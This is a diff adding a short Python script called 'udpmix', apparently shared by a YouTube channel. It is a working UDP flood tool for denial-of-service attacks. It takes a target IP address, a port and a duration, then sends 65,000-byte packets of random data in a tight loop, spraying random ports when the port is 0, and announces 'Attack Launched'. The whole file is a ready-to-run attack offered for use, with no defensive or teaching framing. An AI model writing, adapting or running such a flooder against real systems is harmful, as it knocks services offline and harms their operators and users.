@@ -1,0 +1,42 @@
+#!/usr/bin/python3
+import socket
+import random
+import sys
+import time
+
+if len(sys.argv) == 1:
+    print('')
+    print('Made by youtube.com/@SpigotBypass')
+    print('')
+    sys.exit('Syntax: ./udpmix 127.0.0.1 80 300')
+
+
+def udp_socket_extention():
+    ip = sys.argv[1]
+    port = int(sys.argv[2])
+    dur = int(sys.argv[3])
+
+    randport = port == 0
+    duration = time.time() + dur if dur > 0 else 0
+
+    print('')
+    print(f'\033[91m Attack Launched on {ip}:{port} for {dur} Seconds!')
+    print('\033[0m')
+
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    bytes = random._urandom(65000)
+
+    while True:
+        current_port = random.randint(1, 65535) if randport else port
+
+        if dur <= 0 or time.time() < duration:
+            try:
+                sock.sendto(bytes, (ip, current_port))
+            except Exception as e:
+                print(f"[!] Error: {e}")
+                break
+        else:
+            break
+
+
+udp_socket_extention()
